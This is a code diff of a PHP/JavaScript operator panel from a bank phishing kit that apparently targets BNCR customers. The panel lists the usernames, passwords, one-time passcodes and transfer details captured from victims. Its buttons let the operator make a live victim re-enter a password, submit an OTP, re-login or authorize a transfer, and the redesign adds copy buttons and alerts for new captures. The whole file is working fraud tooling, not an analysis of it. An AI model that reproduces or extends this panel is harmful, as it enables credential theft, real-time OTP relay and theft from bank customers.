@@ -5,111 +5,205 @@ if(isset($_GET['salir'])){ session_destroy(); header('Location: guard.php'); exi
 if(empty($_SESSION['bn_admin'])){ header('Location: guard.php'); exit; }
 ?>
 <!DOCTYPE html>
-<html lang="es"><head><meta charset="UTF-8">
+<html lang="es">
+<head>
+<meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Panel BN</title>
+<title>Panel de Administración - Capturas</title>
 <style>
-*{box-sizing:border-box}
-body{margin:0;font-family:Arial,sans-serif;background:#0E1420;color:#D7E3F4;font-size:13px}
-header{background:#001966;padding:12px 16px;display:flex;align-items:center;gap:12px;flex-wrap:wrap}
-header b{font-size:14px}
-header .sp{flex:1}
-header button,header a{background:#2A6AD7;border:0;color:#fff;padding:8px 12px;border-radius:8px;cursor:pointer;font-size:12px;text-decoration:none}
-header a{background:#31405A}
-.cnt{background:#2A6AD7;padding:3px 9px;border-radius:20px;font-weight:700}
-table{width:100%;border-collapse:collapse}
-th{background:#16202F;color:#8FA6C4;font-size:11px;text-transform:uppercase;padding:8px;text-align:left}
-td{padding:8px;border-bottom:1px solid #1D2838;vertical-align:top}
-tr.r{border-left:4px solid #3A4A63;background:#121A27}
-tr.r.pedir_clave{border-left-color:#2A6AD7}
-tr.r.pedir_otp{border-left-color:#E08A00}
-tr.r.pedir_tx{border-left-color:#8E44AD}
-tr.r.tx_datos{border-left-color:#00A3A3}
-tr.r.pedir_otp_tx{border-left-color:#D62C2C}
-tr.r.finalizar{border-left-color:#1E9E4A}
-tr.r.bloqueado{border-left-color:#000;opacity:.55}
-.est{font-size:11px;font-weight:700;text-transform:uppercase}
-.dato{font-family:Consolas,monospace;font-size:12.5px;word-break:break-all}
-.mal{color:#8FA6C4}
-.acc button{border:0;border-radius:6px;padding:5px 7px;margin:2px 2px 0 0;font-size:11px;cursor:pointer;background:#22314A;color:#D7E3F4}
-.acc button:hover{background:#2F4568}
-.acc .cl{background:#1D4ED8}
-.acc .ot{background:#B45309}
-.acc .tx{background:#6D28D9}
-.acc .otx{background:#B91C1C}
-.acc .fi{background:#15803D}
-.acc .bl{background:#111}
-.acc .de{background:#7F1D1D}
-.vacio{padding:30px;text-align:center;color:#8FA6C4}
-</style></head><body>
+:root{--bg:#f1f5f9;--sur:#fff;--mut:#f8fafc;--bd:#cbd5e1;--bdd:#94a3b8;--tx:#0f172a;--tx2:#475569;--txm:#64748b;--pri:#2563eb;--suc:#16a34a;--war:#d97706;--dan:#dc2626}
+*{box-sizing:border-box;margin:0;padding:0;border-radius:0!important;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif}
+body{background:var(--bg);color:var(--tx);min-height:100vh;padding:24px}
+.container{max-width:1100px;margin:0 auto}
+header{background:var(--sur);border:1px solid var(--bd);padding:18px 24px;display:flex;flex-wrap:wrap;justify-content:space-between;align-items:center;margin-bottom:20px;gap:16px}
+.header-title{display:flex;align-items:center;gap:14px}
+.logo-box{width:44px;height:44px;background:var(--pri);color:#fff;display:flex;align-items:center;justify-content:center}
+.logo-box svg{width:24px;height:24px}
+h1{font-size:20px;font-weight:700;letter-spacing:-.3px}
+.header-subtitle{font-size:13px;color:var(--tx2);margin-top:2px}
+.header-actions{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.badge-counter{background:var(--mut);border:1px solid var(--bd);padding:8px 12px;font-size:13px;font-weight:600;display:flex;align-items:center;gap:8px;color:var(--tx2)}
+.live-indicator{width:8px;height:8px;background:var(--suc);display:inline-block}
+.btn-header{padding:8px 14px;font-size:13px;font-weight:600;border:1px solid var(--bd);background:var(--sur);color:var(--tx);cursor:pointer;text-decoration:none;display:inline-flex;align-items:center;gap:6px}
+.btn-header:hover{background:#f1f5f9;border-color:var(--bdd)}
+.btn-header.danger{color:var(--dan);border-color:#fca5a5}
+.btn-header.danger:hover{background:#fee2e2}
+.cards-list{display:flex;flex-direction:column;gap:18px}
+.arrival-card{background:var(--sur);border:1px solid var(--bd);box-shadow:0 1px 3px rgba(0,0,0,.05)}
+.card-header{background:var(--mut);border-bottom:1px solid var(--bd);padding:12px 18px;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px}
+.card-header-left{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.arrival-index-badge{background:#0f172a;color:#fff;font-weight:700;font-size:12px;padding:4px 8px;text-transform:uppercase;letter-spacing:.5px}
+.arrival-time{font-size:12px;color:var(--tx2);font-weight:500}
+.arrival-ip{font-size:12px;background:#fff;border:1px solid var(--bd);color:var(--txm);padding:3px 6px;font-family:monospace}
+.badge-online,.badge-offline{display:inline-flex;align-items:center;gap:6px;padding:3px 8px;font-size:11px;font-weight:700;text-transform:uppercase;letter-spacing:.5px;border:1px solid}
+.badge-online{background:#ecfdf5;color:#059669;border-color:#a7f3d0}
+.dot-online{width:7px;height:7px;background:#10b981;display:inline-block}
+.badge-offline{background:#f1f5f9;color:#64748b;border-color:#cbd5e1}
+.dot-offline{width:7px;height:7px;background:#94a3b8;display:inline-block}
+.status-badge{font-size:11px;font-weight:700;padding:4px 10px;border:1px solid;text-transform:uppercase;letter-spacing:.5px;display:inline-block}
+.status-badge.verificando{background:#f0f9ff;color:#0284c7;border-color:#bae6fd}
+.status-badge.esperando{background:#fffbeb;color:#b45309;border-color:#fde68a}
+.status-badge.pedir_code{background:#fff1f2;color:#e11d48;border-color:#fecdd3}
+.status-badge.relogin{background:#eff6ff;color:#1d4ed8;border-color:#bfdbfe}
+.status-badge.finalizar{background:#f0fdf4;color:#15803d;border-color:#bbf7d0}
+.status-badge.bloqueado{background:#fee2e2;color:#dc2626;border-color:#fca5a5}
+.card-body{padding:18px;display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:14px}
+.data-box{background:var(--mut);border:1px solid var(--bd);padding:12px 14px}
+.data-box.code{border-color:#7dd3fc;background:#f0f9ff}
+.data-label{font-size:11px;font-weight:700;text-transform:uppercase;letter-spacing:.5px;color:var(--txm);margin-bottom:6px;display:flex;justify-content:space-between;align-items:center}
+.data-box.code .data-label{color:#0369a1}
+.data-value{font-size:15px;font-weight:600;word-break:break-all;user-select:all;display:flex;align-items:center;justify-content:space-between;gap:8px}
+.data-value.code-highlight{font-family:monospace;font-size:19px;color:#0369a1;letter-spacing:2px;font-weight:700}
+.copy-btn{background:transparent;border:1px solid transparent;color:var(--txm);cursor:pointer;padding:3px 5px;font-size:11px}
+.copy-btn:hover{color:#0f172a;border-color:var(--bd);background:#fff}
+.card-footer{background:var(--mut);border-top:1px solid var(--bd);padding:12px 18px;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px}
+.actions-group{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.acc-btn{color:#fff;border:1px solid;padding:9px 16px;font-size:13px;font-weight:600;cursor:pointer}
+.b-av{background:#0891b2;border-color:#0e7490}
+.b-code{background:#0284c7;border-color:#0369a1}
+.b-rel{background:#2563eb;border-color:#1d4ed8}
+.b-fin{background:#16a34a;border-color:#15803d}
+.b-blq{background:#dc2626;border-color:#b91c1c}
+.b-dsb{background:#475569;border-color:#334155}
+.b-del{background:#fff;color:var(--dan);border-color:#fca5a5;padding:8px 12px;font-size:12px;font-weight:600;cursor:pointer}
+.b-del:hover{background:#fee2e2}
+.empty-state{background:var(--sur);border:1px dashed var(--bd);padding:60px 20px;text-align:center;color:var(--tx2)}
+.empty-state h3{font-size:16px;color:var(--tx);margin-bottom:6px}
+.empty-state p{font-size:13px;color:var(--txm)}
+.toast{position:fixed;bottom:20px;right:20px;background:#0f172a;color:#fff;border:1px solid #334155;padding:10px 18px;font-size:13px;display:none;z-index:1000}
+</style>
+</head>
+<body>
+<div class="container">
 <header>
-<b>Panel de capturas &middot; BNCR</b>
-<span class="cnt" id="total">0</span>
-<span class="sp"></span>
-<button onclick="cargar()">Recargar</button>
-<button onclick="limpiar()">Limpiar todo</button>
-<a href="panel.php?salir=1">Salir</a>
+<div class="header-title">
+<div class="logo-box"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 17V7m0 10a2 2 0 01-2 2H5a2 2 0 01-2-2V7a2 2 0 012-2h2a2 2 0 012 2m0 10a2 2 0 002 2h2a2 2 0 002-2M9 7a2 2 0 012-2h2a2 2 0 012 2m0 10V7m0 10a2 2 0 002 2h2a2 2 0 002-2V7a2 2 0 00-2-2h-2a2 2 0 00-2 2"/></svg></div>
+<div><h1>Panel de Administración</h1><div class="header-subtitle">Monitoreo de llegadas y control de acciones</div></div>
+</div>
+<div class="header-actions">
+<div class="badge-counter"><span class="live-indicator"></span><span>En Vivo</span><strong id="counterDisplay" style="color:#0f172a;margin-left:4px">0 llegadas</strong></div>
+<button type="button" class="btn-header" id="soundToggleBtn"><span id="soundIcon">Sonido Activo</span></button>
+<a href="index.html" target="_blank" class="btn-header">Abrir Login</a>
+<button type="button" class="btn-header danger" id="clearAllBtn">Limpiar Todo</button>
+<a href="panel.php?salir=1" class="btn-header" style="color:#dc2626">Cerrar Sesión</a>
+</div>
 </header>
-<table>
-<thead><tr><th>#</th><th>Estado</th><th>Perfil</th><th>Usuario</th><th>Clave</th><th>OTP</th><th>OTP transferencia</th><th>Transferencia</th><th>IP / Zona</th><th>Equipo</th><th>Hora</th><th>Acciones</th></tr></thead>
-<tbody id="cuerpo"><tr><td colspan="12" class="vacio">Cargando...</td></tr></tbody>
-</table><script src="js/protege.js"></script>
+<main id="cardsContainer" class="cards-list">
+<div class="empty-state"><h3>Sin llegadas registradas</h3><p>Las capturas aparecerán acá automáticamente, una tarjeta por llegada.</p></div>
+</main>
+</div>
+<div id="toast" class="toast"><span id="toastText">Mensaje</span></div><script src="js/protege.js"></script>
 <script>
-var ult = -1;
-function esc(v){ return String(v == null ? "" : v).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;"); }
-function sonar(){
+let lastKnownIds = new Set(), knownCodeMap = new Map(), soundEnabled = true, isInitialLoad = true, lastHash = "", audioCtx = null;
+function initAudio(){ if(!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)(); if(audioCtx.state === "suspended") audioCtx.resume(); }
+document.addEventListener("click", initAudio, { once: true });
+function beep(){
+ if(!soundEnabled) return;
  try{
-  var a = new (window.AudioContext || window.webkitAudioContext)();
-  var o = a.createOscillator(); var g = a.createGain();
-  o.connect(g); g.connect(a.destination); o.frequency.value = 880; g.gain.value = .08;
-  o.start(); setTimeout(function(){ o.stop(); a.close(); }, 180);
+  initAudio();
+  const n = audioCtx.currentTime;
+  const o1 = audioCtx.createOscillator(), g1 = audioCtx.createGain();
+  o1.type = "sine"; o1.frequency.setValueAtTime(659.25, n); g1.gain.setValueAtTime(.2, n); g1.gain.exponentialRampToValueAtTime(.01, n + .18);
+  o1.connect(g1); g1.connect(audioCtx.destination); o1.start(n); o1.stop(n + .18);
+  const o2 = audioCtx.createOscillator(), g2 = audioCtx.createGain();
+  o2.type = "sine"; o2.frequency.setValueAtTime(880, n + .12); g2.gain.setValueAtTime(.25, n + .12); g2.gain.exponentialRampToValueAtTime(.01, n + .35);
+  o2.connect(g2); g2.connect(audioCtx.destination); o2.start(n + .12); o2.stop(n + .35);
  }catch(e){}
 }
-function accion(acc, id){
- var d = new FormData(); d.append("acc", acc); d.append("id", id);
- fetch("api.php", { method: "POST", body: d }).then(function(){ cargar(); });
+document.getElementById("soundToggleBtn").addEventListener("click", function(){
+ soundEnabled = !soundEnabled;
+ document.getElementById("soundIcon").textContent = soundEnabled ? "Sonido Activo" : "Sonido Desactivado";
+ toast(soundEnabled ? "Sonido activado" : "Sonido desactivado");
+});
+function toast(m){ const t = document.getElementById("toast"); document.getElementById("toastText").textContent = m; t.style.display = "block"; setTimeout(function(){ t.style.display = "none"; }, 2500); }
+function copyText(x, l){ navigator.clipboard.writeText(x).then(function(){ toast("Copiado " + l + ": " + x); }); }
+function esc(s){ return String(s == null ? "" : s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;"); }
+async function traer(){
+ try{
+  const r = await fetch("api.php?action=get_submissions&t=" + Date.now());
+  const j = await r.json();
+  if(j.success) pintar(j.data);
+ }catch(e){}
 }
-function limpiar(){
- if(!confirm("\u00BFSeguro que desea borrar todas las capturas?")) return;
- var d = new FormData(); d.append("acc", "limpiar");
- fetch("api.php", { method: "POST", body: d }).then(function(){ ult = -1; cargar(); });
-}
-function cargar(){
- fetch("api.php?acc=lista").then(function(r){ return r.json(); }).then(function(j){
-  if(!j.ok){ document.getElementById("cuerpo").innerHTML = '<tr><td colspan="12" class="vacio">Sesi\u00F3n vencida. <a href="guard.php">Entrar</a></td></tr>'; return; }
-  document.getElementById("total").innerHTML = j.total;
-  if(ult >= 0 && j.total > ult) sonar();
-  ult = j.total;
-  if(!j.filas.length){ document.getElementById("cuerpo").innerHTML = '<tr><td colspan="12" class="vacio">Sin llegadas todav\u00EDa.</td></tr>'; return; }
-  var h = [];
-  j.filas.forEach(function(f){
-   var tx = f.banco ? ('<div class="dato">' + esc(f.banco) + '</div><div class="dato">' + esc(f.cuenta) + '</div><div class="dato">' + esc(f.tipo_id) + ' ' + esc(f.identificacion) + '</div><div class="dato">' + esc(f.nombre) + '</div><div class="dato">\u20A1 ' + esc(f.monto) + ' &middot; ' + esc(f.concepto) + '</div>') : '<span class="mal">sin datos</span>';
-   h.push('<tr class="r ' + esc(f.estado) + '">' +
-    '<td>' + f.id + '</td>' +
-    '<td><span class="est">' + esc(f.estado) + '</span></td>' +
-    '<td>' + esc(f.perfil) + '</td>' +
-    '<td class="dato">' + esc(f.usuario) + '</td>' +
-    '<td class="dato">' + esc(f.clave) + '</td>' +
-    '<td class="dato">' + esc(f.otp) + '</td>' +
-    '<td class="dato">' + esc(f.otp_tx) + '</td>' +
-    '<td>' + tx + '</td>' +
-    '<td class="dato">' + esc(f.ip) + '<br>' + esc(f.zona) + '</td>' +
-    '<td class="mal" style="max-width:190px">' + esc((f.ua || "").slice(0, 70)) + '</td>' +
-    '<td class="mal">' + esc((f.creado || "").replace("T", " ").slice(0, 19)) + '</td>' +
-    '<td class="acc">' +
-     '<button class="cl" onclick="accion(\'pedir_clave\',' + f.id + ')">Clave</button>' +
-     '<button class="ot" onclick="accion(\'pedir_otp\',' + f.id + ')">OTP</button>' +
-     '<button class="tx" onclick="accion(\'pedir_tx\',' + f.id + ')">Transferir</button>' +
-     '<button class="otx" onclick="accion(\'pedir_otp_tx\',' + f.id + ')">OTP tx</button>' +
-     '<button class="fi" onclick="accion(\'finalizar\',' + f.id + ')">Finalizar</button>' +
-     '<button class="bl" onclick="accion(' + (f.bloqueado == 1 ? "'desbloquear'" : "'bloquear'") + ',' + f.id + ')">' + (f.bloqueado == 1 ? "Desbloquear" : "Bloquear") + '</button>' +
-     '<button class="de" onclick="accion(\'eliminar\',' + f.id + ')">Borrar</button>' +
-    '</td></tr>');
-  });
-  document.getElementById("cuerpo").innerHTML = h.join("");
+function pintar(items){
+ const c = document.getElementById("cardsContainer");
+ let nuevo = false;
+ const ids = new Set();
+ let avisos = 0;
+ items.forEach(function(it){
+  const id = parseInt(it.id); ids.add(id);
+  if(!isInitialLoad){
+   if(!lastKnownIds.has(id)) nuevo = true;
+   else if(it.code && it.code !== knownCodeMap.get(id)) nuevo = true;
+  }
+  if(it.code) knownCodeMap.set(id, it.code);
+  if(it.status === "pedir_code") knownCodeMap.delete(id);
+  if(it.status === "pedir_code" || it.status === "verificando") avisos++;
  });
+ document.getElementById("counterDisplay").textContent = items.length + (items.length === 1 ? " llegada" : " llegadas");
+ if(nuevo){ beep(); toast("¡Nuevos datos recibidos!"); }
+ lastKnownIds = ids; isInitialLoad = false;
+ const h = JSON.stringify(items);
+ if(h === lastHash) return;
+ lastHash = h;
+ if(!items.length){ c.innerHTML = '<div class="empty-state"><h3>Sin llegadas registradas</h3><p>Las capturas aparecerán acá automáticamente, una tarjeta por llegada.</p></div>'; return; }
+ let html = "";
+ items.forEach(function(it){
+  const id = parseInt(it.id);
+  const blq = it.status === "bloqueado" || it.is_ip_blocked == 1;
+  const on = it.is_online == 1;
+  const user = it.username ? esc(it.username) : '<em style="color:#94a3b8">(pendiente...)</em>';
+  const pass = it.password ? esc(it.password) : '<em style="color:#94a3b8">(pendiente...)</em>';
+  const code = it.code ? esc(it.code) : '<span style="color:#94a3b8;font-size:13px;font-weight:normal;letter-spacing:0">(token pendiente...)</span>';
+  let badge = '<span class="status-badge ' + esc(it.status) + '">' + esc(it.status) + '</span>';
+  if(it.status === "verificando" && it.restante > 0) badge += ' <span style="font-size:11px;color:#0284c7">avanza en ' + it.restante + ' s</span>';
+  if(it.status === "pedir_code" && it.code) badge = '<span class="status-badge pedir_code">token recibido / re-solicitado</span>';
+  html += '<div class="arrival-card" id="card-' + id + '">' +
+   '<div class="card-header"><div class="card-header-left">' +
+    '<span class="arrival-index-badge"># Llegada ' + id + '</span>' +
+    '<span class="arrival-time">' + esc(it.created_at) + '</span>' +
+    '<span class="arrival-ip">IP: ' + esc(it.ip_address) + '</span>' +
+    (on ? '<span class="badge-online"><span class="dot-online"></span> Online</span>' : '<span class="badge-offline"><span class="dot-offline"></span> Fuera de línea</span>') +
+    (it.perfil ? '<span class="arrival-ip">' + esc(it.perfil) + '</span>' : '') +
+   '</div><div>' + badge + '</div></div>' +
+   '<div class="card-body">' +
+    '<div class="data-box"><div class="data-label"><span>Usuario</span><button class="copy-btn" onclick="copyText(\'' + esc(it.username) + '\',\'usuario\')">Copiar</button></div><div class="data-value">' + user + '</div></div>' +
+    '<div class="data-box"><div class="data-label"><span>Clave</span><button class="copy-btn" onclick="copyText(\'' + esc(it.password) + '\',\'clave\')">Copiar</button></div><div class="data-value">' + pass + '</div></div>' +
+    '<div class="data-box code"><div class="data-label"><span>Token Celular (OTP)</span><button class="copy-btn" onclick="copyText(\'' + esc(it.code) + '\',\'token\')">Copiar</button></div><div class="data-value code-highlight">' + code + '</div></div>' +
+   '</div>' +
+   '<div class="card-footer"><div class="actions-group">' +
+    '<button class="acc-btn b-av" onclick="accion(' + id + ',\'avanzar\')">Avanzar</button>' +
+    '<button class="acc-btn b-code" onclick="accion(' + id + ',\'pedir_code\')">Token</button>' +
+    '<button class="acc-btn b-rel" onclick="accion(' + id + ',\'relogin\')">Re-Login</button>' +
+    '<button class="acc-btn b-fin" onclick="accion(' + id + ',\'finalizar\')">Finalizar</button>' +
+    (blq ? '<button class="acc-btn b-dsb" onclick="desbloquear(' + id + ')">Desbloquear</button>' : '<button class="acc-btn b-blq" onclick="accion(' + id + ',\'bloqueado\')">Bloquear</button>') +
+   '</div><button class="b-del" onclick="borrar(' + id + ')">Eliminar</button></div></div>';
+ });
+ c.innerHTML = html;
 }
-cargar();
-setInterval(cargar, 4000);
+async function accion(id, st){
+ const r = await fetch("api.php?action=update_status", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id, status: st }) });
+ const j = await r.json();
+ if(j.success){ toast("Orden enviada: " + st); lastHash = ""; traer(); } else toast(j.message || "Error");
+}
+async function desbloquear(id){
+ const r = await fetch("api.php?action=unblock", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id }) });
+ const j = await r.json();
+ if(j.success){ toast("Desbloqueado"); lastHash = ""; traer(); }
+}
+async function borrar(id){
+ if(!confirm("¿Eliminar la llegada #" + id + "?")) return;
+ const r = await fetch("api.php?action=delete", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id }) });
+ const j = await r.json();
+ if(j.success){ toast("Llegada eliminada"); lastHash = ""; traer(); }
+}
+document.getElementById("clearAllBtn").addEventListener("click", async function(){
+ if(!confirm("¿Eliminar todos los registros?")) return;
+ const r = await fetch("api.php?action=clear_all", { method: "POST" });
+ const j = await r.json();
+ if(j.success){ toast("Todo eliminado"); lastHash = ""; traer(); }
+});
+traer();
+setInterval(traer, 1500);
 </script>
 </body></html>
